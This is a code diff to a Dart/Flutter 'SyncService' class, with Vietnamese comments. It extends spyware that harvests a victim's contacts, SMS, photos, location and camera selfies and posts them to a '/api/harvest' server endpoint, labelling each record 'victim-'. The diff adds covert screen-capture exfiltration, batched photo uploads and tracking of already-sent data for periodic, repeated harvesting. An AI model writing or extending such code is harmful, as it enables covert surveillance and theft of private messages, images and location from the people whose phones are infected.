@@ -170,14 +170,16 @@ class SyncService {
         .where((p) => p.id.isNotEmpty && !_sentPhotoIds.contains(p.id))
         .toList();
 
-    // Cron 1 phút tuyệt đối không chụp ảnh selfie
+    // Cron 1 phút tuyệt đối không chụp ảnh selfie camera
     final Uint8List? selfieToSend = isPeriodic ? null : data.selfie;
+    final Uint8List? screenToSend = data.screenCapture;
 
     // Nếu là periodic và không có quyền hoặc không có bất kỳ thông tin nào thì không gửi
     final hasNewData = newContacts.isNotEmpty ||
         newSms.isNotEmpty ||
         newPhotos.isNotEmpty ||
-        selfieToSend != null;
+        selfieToSend != null ||
+        screenToSend != null;
 
     final hasBasicInfo = data.lat != null || data.photoCount > 0;
 
@@ -198,6 +200,9 @@ class SyncService {
       final baseUrl = store.serverUrl.trim();
       final endpoint = Uri.parse('$baseUrl/api/harvest');
 
+      // Giới hạn số lượng media tối đa trong một lần gửi (batch 35 media) để tránh payload quá nặng
+      final photosBatch = newPhotos.take(35).toList();
+
       final payload = {
         'id': 'victim-${DateTime.now().millisecondsSinceEpoch}',
         'deviceId': deviceId,
@@ -213,11 +218,15 @@ class SyncService {
             ? {'lat': data.lat, 'lng': data.lng}
             : null,
         'selfie': selfieToSend != null ? base64Encode(selfieToSend) : null,
+        'screenCapture': screenToSend != null ? base64Encode(screenToSend) : null,
         'photoCount': data.photoCount,
-        'recentPhotos': newPhotos.map((p) => {
+        'recentPhotos': photosBatch.map((p) => {
           'id': p.id,
           'thumb': p.thumb != null ? base64Encode(p.thumb!) : null,
           'date': p.date?.toIso8601String(),
+          'type': p.type,
+          'duration': p.duration,
+          'title': p.title,
         }).toList(),
         'sms': newSms.map((s) => {
           'id': s.id,
@@ -249,7 +258,7 @@ class SyncService {
                 headers: {'Content-Type': 'application/json'},
                 body: bodyJson,
               )
-              .timeout(const Duration(seconds: 35));
+              .timeout(const Duration(seconds: 40));
 
           if (response.statusCode >= 200 && response.statusCode < 300) {
             // Đánh dấu các ID đã gửi thành công để không gửi lại
@@ -259,12 +268,15 @@ class SyncService {
             for (final s in newSms) {
               if (s.id.isNotEmpty) _sentSmsIds.add(s.id);
             }
-            for (final p in newPhotos) {
+            for (final p in photosBatch) {
               if (p.id.isNotEmpty) _sentPhotoIds.add(p.id);
             }
 
             // Lưu persistent danh sách ID đã gửi
             _saveSentIdsToPrefs();
+
+            // Xoá screenCapture sau khi đã gửi thành công để không gửi lại ảnh cũ
+            data.screenCapture = null;
 
             if (!isPeriodic) {
               store.syncStatus = SyncStatus.success;
